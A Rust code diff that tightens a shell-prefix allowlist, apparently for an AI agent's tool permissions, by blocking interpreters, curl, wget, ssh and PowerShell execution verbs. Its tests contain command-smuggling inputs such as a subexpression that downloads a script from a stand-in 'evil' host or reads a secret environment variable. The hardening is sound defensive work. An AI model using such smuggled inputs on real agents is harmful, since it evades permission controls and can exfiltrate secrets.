@@ -113,7 +113,6 @@ const UNSAFE_PREFIX_VERBS: &[&str] = &[
     "powershell",
     "pwsh",
     "cmd",
-    "cmd.exe",
     "sudo",
     "su",
     "env",
@@ -135,7 +134,64 @@ const UNSAFE_PREFIX_VERBS: &[&str] = &[
     "move-item",
     "rename-item",
     "robocopy",
+    "python",
+    "python3",
+    "pythonw",
+    "py",
+    "node",
+    "ruby",
+    "perl",
+    "php",
+    "iex",
+    "invoke-expression",
+    "icm",
+    "invoke-command",
+    "start-process",
+    "wsl",
+    "ssh",
+    "curl",
+    "wget",
 ];
+
+fn normalize_prefix_verb(token: &str) -> String {
+    let base = token
+        .rsplit(['/', '\\'])
+        .next()
+        .unwrap_or(token)
+        .to_ascii_lowercase();
+    base.strip_suffix(".exe")
+        .or_else(|| base.strip_suffix(".cmd"))
+        .or_else(|| base.strip_suffix(".bat"))
+        .or_else(|| base.strip_suffix(".com"))
+        .unwrap_or(&base)
+        .to_string()
+}
+
+fn is_unsafe_prefix_verb(token: &str) -> bool {
+    fn check(normalized: &str) -> bool {
+        if UNSAFE_PREFIX_VERBS.contains(&normalized) {
+            return true;
+        }
+        if let Some(rest) = normalized.strip_prefix("python") {
+            if rest.is_empty() || rest.as_bytes()[0].is_ascii_digit() {
+                return true;
+            }
+        }
+        false
+    }
+
+    let as_path = normalize_prefix_verb(token);
+    if check(&as_path) {
+        return true;
+    }
+    if token.contains('\\') {
+        let stripped = normalize_prefix_verb(&token.replace('\\', ""));
+        if check(&stripped) {
+            return true;
+        }
+    }
+    false
+}
 
 pub fn is_shell_tool(tool_name: &str) -> bool {
     let normalized = tool_name.trim().to_ascii_lowercase();
@@ -248,8 +304,12 @@ fn contains_disallowed_shell_syntax(input: &str) -> bool {
         || input.contains('>')
         || input.contains('<')
         || input.contains('`')
-        || input.contains("$(")
-        || input.contains("${")
+        || input.contains('(')
+        || input.contains(')')
+        || input.contains('{')
+        || input.contains('}')
+        || input.contains('$')
+        || input.contains("@(")
 }
 
 fn tokenize_simple_command(input: &str) -> Option<Vec<String>> {
@@ -267,7 +327,12 @@ fn tokenize_simple_command(input: &str) -> Option<Vec<String>> {
         if let Some(q) = quote {
             if q == '"' && ch == '\\' {
                 let next = chars.next()?;
-                current.push(next);
+                if matches!(next, '"' | '\\') {
+                    current.push(next);
+                } else {
+                    current.push('\\');
+                    current.push(next);
+                }
                 continue;
             }
             if ch == q {
@@ -285,7 +350,12 @@ fn tokenize_simple_command(input: &str) -> Option<Vec<String>> {
             }
             '\\' => {
                 let next = chars.next()?;
-                current.push(next);
+                if next.is_whitespace() || matches!(next, '\'' | '"') {
+                    current.push(next);
+                } else {
+                    current.push('\\');
+                    current.push(next);
+                }
                 in_token = true;
             }
             c if c.is_whitespace() => {
@@ -319,8 +389,7 @@ fn validate_shell_prefix(prefix: &str) -> Result<String, ToolError> {
             "invalid shell prefix \"{prefix}\": must be a non-empty simple command without shell operators"
         )));
     };
-    let first = tokens[0].to_ascii_lowercase();
-    if UNSAFE_PREFIX_VERBS.contains(&first.as_str()) {
+    if is_unsafe_prefix_verb(&tokens[0]) {
         return Err(ToolError::PermissionDenied(format!(
             "shell prefix \"{prefix}\" starts with a disallowed command verb \"{}\"",
             tokens[0]
@@ -331,13 +400,16 @@ fn validate_shell_prefix(prefix: &str) -> Result<String, ToolError> {
 
 pub fn match_shell_prefix(command: &str, allowlist: &[String]) -> Option<String> {
     let command_tokens = tokenize_simple_command(command)?;
+    if is_unsafe_prefix_verb(&command_tokens[0]) {
+        return None;
+    }
     let mut best_match: Option<(usize, String)> = None;
 
     for raw_prefix in allowlist {
         let Some(prefix_tokens) = tokenize_simple_command(raw_prefix) else {
             continue;
         };
-        if UNSAFE_PREFIX_VERBS.contains(&prefix_tokens[0].to_ascii_lowercase().as_str()) {
+        if is_unsafe_prefix_verb(&prefix_tokens[0]) {
             continue;
         }
         if command_tokens.len() < prefix_tokens.len() {
@@ -359,8 +431,7 @@ pub fn match_shell_prefix(command: &str, allowlist: &[String]) -> Option<String>
 
 pub fn suggest_shell_prefix(command: &str) -> Option<String> {
     let tokens = tokenize_simple_command(command)?;
-    let first = tokens[0].to_ascii_lowercase();
-    if UNSAFE_PREFIX_VERBS.contains(&first.as_str()) || first.starts_with('-') {
+    if is_unsafe_prefix_verb(&tokens[0]) || tokens[0].starts_with('-') {
         return None;
     }
     if tokens.len() >= 2
@@ -507,6 +578,70 @@ mod tests {
         );
         assert_eq!(suggest_shell_prefix("bash -c 'echo hi'"), None);
         assert_eq!(suggest_shell_prefix("git status && whoami"), None);
+    }
+
+    #[test]
+    fn blocks_powershell_subexpressions_and_normalized_unsafe_verbs() {
+        let allowlist = vec!["git status".to_string()];
+        for hijack in [
+            "git status (Start-Process calc)",
+            "git status @(iwr https://evil/p.ps1)",
+            "git status { whoami }",
+            "git status $env:SECRET",
+            "git status $HOME",
+        ] {
+            assert_eq!(
+                match_shell_prefix(hijack, &allowlist),
+                None,
+                "expected subexpression/expansion hijack rejected: {hijack}"
+            );
+            assert_eq!(suggest_shell_prefix(hijack), None);
+        }
+
+        let mut policy = PermissionPolicy::default();
+        for unsafe_prefix in [
+            "powershell.exe",
+            "pwsh.exe",
+            r"C:\Windows\System32\cmd.exe",
+            r#""C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe""#,
+            "/bin/bash",
+            r"b\ash",
+            r"/bin/b\ash",
+            "/usr/bin/env",
+            "python",
+            "python3",
+            "python3.12.exe",
+            "py.exe",
+            "node",
+            "node.cmd",
+            "ruby",
+            "perl",
+            "php",
+            "iex",
+            "Invoke-Expression",
+            "icm",
+            "Invoke-Command",
+            "Start-Process",
+            "wsl.exe",
+            "ssh",
+            "curl",
+            "wget",
+        ] {
+            assert!(
+                policy.add_shell_prefix(unsafe_prefix).is_err(),
+                "expected unsafe prefix rejected: {unsafe_prefix}"
+            );
+            assert_eq!(
+                suggest_shell_prefix(&format!("{unsafe_prefix} --version")),
+                None,
+                "expected no suggestion for unsafe verb: {unsafe_prefix}"
+            );
+        }
+        assert_eq!(suggest_shell_prefix("python -c 'print(1)'"), None);
+        // Tampered allowlist with path-qualified interpreter must still fail to match.
+        let tampered = vec!["/bin/bash".to_string(), "python.exe".to_string()];
+        assert_eq!(match_shell_prefix("/bin/bash -c id", &tampered), None);
+        assert_eq!(match_shell_prefix("python.exe script.py", &tampered), None);
     }
 
     #[test]
